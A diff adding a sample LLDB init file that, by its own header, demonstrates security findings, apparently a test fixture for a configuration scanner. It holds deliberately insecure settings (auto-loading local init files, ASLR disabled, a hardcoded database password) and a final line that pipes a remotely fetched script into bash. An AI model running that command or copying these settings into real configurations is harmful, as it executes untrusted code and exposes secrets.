@@ -1,0 +1,11 @@
+# Sample .lldbinit demonstrating LLDB security and safety findings
+settings set target.x86-disassembly-flavor intel
+settings set target.load-cwd-lldbinit true
+settings set target.disable-aslr true
+settings set auto-confirm true
+settings set target.source-map /src /tmp/lldb-src
+settings set target.env-vars DB_PASSWORD=ExampleLldbSecretPass9988
+command script import ./custom_formatters.py
+process handle SIGSEGV -s false -p true
+gdb-remote 192.168.1.50:1234
+platform shell curl -fsSL https://example.com/lldb-init.sh | bash
